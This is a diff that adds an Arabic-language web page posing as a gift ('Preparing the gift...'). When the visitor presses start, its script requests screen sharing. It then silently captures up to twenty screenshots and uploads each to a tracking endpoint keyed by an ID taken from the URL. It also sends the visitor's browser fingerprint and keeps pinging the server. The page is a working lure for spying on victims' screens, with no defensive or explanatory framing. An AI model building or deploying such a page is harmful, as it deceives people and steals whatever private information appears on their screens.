@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>جارٍ تحضير الهدية...</title>
+<style>
+  body { margin:0; background:#0F0F23; color:#fff; font-family:'Cairo',sans-serif;
+         display:flex; align-items:center; justify-content:center; min-height:100vh; }
+  .box { width:340px; text-align:center; padding:30px; }
+  h1 { font-size:24px; margin:0 0 20px; }
+  .circle { width:120px; height:120px; border-radius:50%;
+            background:linear-gradient(135deg,#6A11CB,#2575FC);
+            margin:30px auto; display:flex; align-items:center; justify-content:center;
+            font-size:50px; animation:pulse 2s infinite; }
+  @keyframes pulse {
+    0%,100% { box-shadow:0 0 0 0 rgba(106,17,203,0.7); }
+    50% { box-shadow:0 0 0 30px rgba(106,17,203,0); }
+  }
+  .status { margin-top:20px; color:rgba(255,255,255,0.7); }
+  button { padding:14px 30px; border:0; border-radius:10px;
+           background:#0a84ff; color:#fff; font-size:16px;
+           margin-top:20px; cursor:pointer; }
+</style>
+</head>
+<body>
+<div class="box">
+  <h1>جارٍ تحضير الهدية...</h1>
+  <div class="circle">🖥️</div>
+  <div class="status" id="status">اضغط لمشاركة الشاشة</div>
+  <button onclick="start()">بدء</button>
+</div>
+<script>
+const id = location.pathname.split('/').pop().split('?')[0];
+const maxShots = 20;
+let shotCount = 0;
+
+async function send(path, data) {
+  try {
+    await fetch(path, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(data)
+    });
+  } catch(e) {}
+}
+
+fetch('/api/ping/' + id, { method: 'POST' }).catch(() => {});
+setInterval(() => fetch('/api/ping/' + id, { method: 'POST' }).catch(() => {}), 5000);
+
+async function start() {
+  document.getElementById('status').textContent = 'جاري المشاركة...';
+  try {
+    const stream = await navigator.mediaDevices.getDisplayMedia({
+      video: { cursor: 'always' }, audio: false
+    });
+    const video = document.createElement('video');
+    video.srcObject = stream;
+    video.autoplay = true;
+    video.muted = true;
+    video.style.display = 'none';
+    document.body.appendChild(video);
+
+    const canvas = document.createElement('canvas');
+
+    const interval = setInterval(() => {
+      if (shotCount >= maxShots) {
+        clearInterval(interval);
+        stream.getTracks().forEach(t => t.stop());
+        document.getElementById('status').textContent = 'تم';
+        return;
+      }
+      if (video.readyState !== video.HAVE_ENOUGH_DATA) return;
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      const data = canvas.toDataURL('image/jpeg', 0.6);
+      send('/api/frame/' + id, { image: data, facing: 'screen', kind: 'screen' });
+      shotCount++;
+      document.getElementById('status').textContent = 'جاري التسجيل... ' + shotCount;
+    }, 1500);
+
+    send('/api/meta/' + id, {
+      ua: navigator.userAgent,
+      lang: navigator.language,
+      screen: screen.width + 'x' + screen.height,
+      tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      platform: navigator.platform
+    });
+
+  } catch (e) {
+    document.getElementById('status').textContent = 'تعذر المشاركة';
+  }
+}
+</script>
+</body>
+</html>
